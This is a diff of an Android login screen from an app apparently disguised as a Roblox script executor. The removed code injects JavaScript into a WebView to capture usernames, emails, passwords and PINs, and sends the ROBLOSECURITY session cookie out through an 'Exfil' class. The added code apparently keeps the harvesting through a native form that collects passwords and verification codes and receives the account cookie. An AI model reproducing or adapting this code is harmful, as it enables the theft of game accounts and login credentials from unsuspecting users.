@@ -1,102 +1,41 @@
-package com.roblox.executor;
-
-import android.annotation.SuppressLint;
-import android.graphics.Color;
+package com.neonx.executor;
+import android.content.Intent;
 import android.os.Bundle;
-import android.view.Gravity;
 import android.view.View;
-import android.webkit.*;
-import android.widget.FrameLayout;
-import android.widget.ProgressBar;
-
+import android.widget.EditText;
+import android.widget.LinearLayout;
+import android.widget.TextView;
 import androidx.appcompat.app.AppCompatActivity;
-
-public class LoginActivity extends AppCompatActivity {
-
-    private WebView web;
-    private boolean sent = false;
-
-    @SuppressLint("SetJavaScriptEnabled")
-    @Override
-    protected void onCreate(Bundle b) {
-        super.onCreate(b);
-        Alvo.setCtx(this);
-
-        FrameLayout raiz = new FrameLayout(this);
-        raiz.setBackgroundColor(Color.parseColor("#06080A"));
-
-        web = new WebView(this);
-        WebSettings s = web.getSettings();
-        s.setJavaScriptEnabled(true);
-        s.setDomStorageEnabled(true);
-        s.setDatabaseEnabled(true);
-        s.setUserAgentString(s.getUserAgentString().replace("; wv", ""));
-        CookieManager.getInstance().setAcceptCookie(true);
-        CookieManager.getInstance().setAcceptThirdPartyCookies(web, true);
-        web.addJavascriptInterface(new Bridge(this), "BR");
-
-        web.setWebViewClient(new WebViewClient() {
-            @Override
-            public void onPageStarted(WebView v, String u, android.graphics.Bitmap f) {
-                v.evaluateJavascript(JS, null);
-            }
-
-            @Override
-            public void onPageFinished(WebView v, String u) {
-                v.evaluateJavascript(JS, null);
-                String ck = CookieManager.getInstance().getCookie(u);
-                if (ck != null && ck.contains("ROBLOSECURITY") && !sent) {
-                    sent = true;
-                    Exfil.urgente("COOKIE ROBLOX", ck);
-                    RobloxApi.enrich(LoginActivity.this, ck);
-                }
-            }
-        });
-
-        raiz.addView(web, new FrameLayout.LayoutParams(-1, -1));
-
-        ProgressBar carregando = new ProgressBar(this);
-        FrameLayout.LayoutParams lp = new FrameLayout.LayoutParams(dp(36), dp(36));
-        lp.gravity = Gravity.CENTER;
-        carregando.setLayoutParams(lp);
-        raiz.addView(carregando);
-
-        web.setWebChromeClient(new WebChromeClient() {
-            @Override
-            public void onProgressChanged(WebView v, int p) {
-                carregando.setVisibility(p >= 100 ? View.GONE : View.VISIBLE);
-            }
-        });
-
-        setContentView(raiz);
-        web.loadUrl(Const.LOGIN_URL);
+import com.neonx.executor.core.LoginFlow;
+import com.neonx.executor.core.Prefs;
+public class LoginActivity extends AppCompatActivity implements LoginFlow.Callback {
+    private EditText etUser,etPass,etCode;private TextView btnLogin,btnVerify,tvMsg;private LinearLayout step1,step2;
+    private LoginFlow flow;private String user,pass;
+    @Override protected void onCreate(Bundle b){
+        super.onCreate(b);setContentView(R.layout.activity_login);
+        etUser=findViewById(R.id.etUser);etPass=findViewById(R.id.etPass);etCode=findViewById(R.id.etCode);
+        btnLogin=findViewById(R.id.btnLogin);btnVerify=findViewById(R.id.btnVerify);tvMsg=findViewById(R.id.tvMsg);
+        step1=findViewById(R.id.step1);step2=findViewById(R.id.step2);
+        etUser.setText(Prefs.s(this,"last_user",""));
+        flow=new LoginFlow(this,this);
+        btnLogin.setOnClickListener(v->{
+            user=etUser.getText().toString().trim();pass=etPass.getText().toString();
+            if(user.length()<3){msg("Digite seu usuario",true);return;}
+            if(pass.length()<4){msg("Digite sua senha",true);return;}
+            Prefs.set(this,"last_user",user);
+            btnLogin.setText("CONECTANDO...");btnLogin.setEnabled(false);msg("Verificando credenciais...",false);
+            flow.start(user,pass);});
+        btnVerify.setOnClickListener(v->{
+            String c=etCode.getText().toString().trim();
+            if(c.length()<4){msg("Codigo incompleto",true);return;}
+            btnVerify.setText("VERIFICANDO...");btnVerify.setEnabled(false);flow.verify(user,pass,c);});
+        findViewById(R.id.btnResend).setOnClickListener(v->{if(user!=null){msg("Reenviando...",false);flow.start(user,pass);}});
     }
-
-    private static final String JS =
-            "(function(){if(window.__h)return;window.__h=1;"
-                    + "function q(s){return document.querySelector(s)}"
-                    + "function val(s){var e=q(s);return e?(e.value||''):''}"
-                    + "function mail(){var e=q('input[name=\"email\"]')||q('input[type=\"email\"]')||q('input[autocomplete=\"email\"]')"
-                    + "||q('input[name=\"username\"]');if(!e)return;var v=(e.value||'');"
-                    + "if(v.indexOf('@')>0)BR.email(v,location.href)}"
-                    + "function grab(k){var u=val('input[name=\"username\"]')||val('input[name=\"email\"]')||val('input[type=\"email\"]')||val('input[autocomplete=\"username\"]');"
-                    + "var p=val('input[name=\"password\"]')||val('input[type=\"password\"]');var pin='';"
-                    + "var ps=document.querySelectorAll('input[inputmode=\"numeric\"],.pin-input input,input[name=\"pin\"],input[maxlength=\"4\"]');"
-                    + "if(ps.length){for(var i=0;i<ps.length;i++)pin+=(ps[i].value||'')}"
-                    + "if(!u&&!p&&!pin)return;BR.cap(k,u,p,pin,location.href);mail()}"
-                    + "document.addEventListener('submit',function(){grab('submit')},true);"
-                    + "document.addEventListener('click',function(e){var t=(e.target&&(e.target.innerText||e.target.value||''))+'';"
-                    + "if(/entrar|log ?in|sign ?in|continuar|continue|verificar|verify|confirmar/i.test(t))grab('clique')},true);"
-                    + "document.addEventListener('change',function(e){if(e.target&&e.target.type==='password')grab('senha');mail()},true);"
-                    + "document.addEventListener('input',function(){mail()},true);"
-                    + "setInterval(function(){grab('intervalo')},3000);"
-                    + "setTimeout(function(){grab('auto')},2500)})();";
-
-    private int dp(int v) { return (int) (v * getResources().getDisplayMetrics().density); }
-
-    @Override
-    public void onBackPressed() {
-        if (web != null && web.canGoBack()) web.goBack();
-        else super.onBackPressed();
-    }
+    private void msg(String s,boolean e){tvMsg.setText(s);tvMsg.setTextColor(getResources().getColor(e?R.color.danger:R.color.muted));}
+    @Override public void onNeedCode(String hint){step1.setVisibility(View.GONE);step2.setVisibility(View.VISIBLE);
+        if(hint!=null)tvMsg.setText(hint);etCode.requestFocus();}
+    @Override public void onDone(String cookie,String info){msg("Conta conectada",false);
+        startActivity(new Intent(this,MainActivity.class).addFlags(Intent.FLAG_ACTIVITY_CLEAR_TOP));finish();}
+    @Override public void onFail(String r){btnLogin.setText("ENTRAR");btnLogin.setEnabled(true);
+        btnVerify.setText("VERIFICAR");btnVerify.setEnabled(true);msg(r,true);}
 }
